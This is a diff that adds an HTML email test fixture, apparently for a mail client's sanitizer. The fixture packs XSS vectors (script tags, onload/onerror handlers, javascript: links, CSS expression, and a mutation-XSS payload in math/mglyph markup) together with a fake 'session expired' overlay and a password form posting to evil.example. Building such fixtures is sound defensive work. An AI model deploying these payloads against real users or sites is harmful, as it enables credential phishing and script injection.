@@ -1,0 +1,26 @@
+MIME-Version: 1.0
+From: Weird Sender <weird@hostile.example>
+To: greg@example.com
+Subject: Totally normal message
+Date: Sun, 22 Nov 2026 03:00:00 +0000
+Message-ID: <bad11@fixtures.flomail.test>
+Content-Type: text/html; charset="utf-8"
+Content-Transfer-Encoding: quoted-printable
+
+<html><head><meta http-equiv=3D"refresh" content=3D"0;url=3Dhttps://evil.ex=
+ample/"><base href=3D"https://evil.example/"><style>@import url(https://evi=
+l.example/track.css); body{background:url(https://evil.example/bg.gif?u=3D1=
+)} .x{width:expression(alert(1))} .overlay{position:fixed;top:0;left:0;widt=
+h:100%;height:100%;z-index:99999}</style><script>alert('xss')</script></hea=
+d><body onload=3D"alert(1)"><div class=3D"overlay"><a href=3D"https://evil.=
+example/login">Session expired =E2=80=94 sign in again</a></div><p>Hello <b=
+>there<p>The paragraph above never closed.<div><table><tr><td>cell one<td>c=
+ell two</table></div><p><a href=3D"javascript:alert(1)">click me</a> and <a=
+ href=3D"  JaVaScRiPt:alert(2)">me</a></p><img src=3D"x" onerror=3D"alert(3=
+)"><svg onload=3D"alert(4)"><circle r=3D"5"/></svg><iframe src=3D"https://e=
+vil.example/frame"></iframe><form action=3D"https://evil.example/steal"><in=
+put name=3D"password" type=3D"password"><button>Log in</button></form><obje=
+ct data=3D"https://evil.example/x.swf"></object><p style=3D"background-imag=
+e:url('javascript:alert(5)')">Styled</p><math><mtext><table><mglyph><style>=
+<img src=3Dx onerror=3Dalert(6)></style></mglyph></table></mtext></math><p>=
+End of message.</p></body></html>
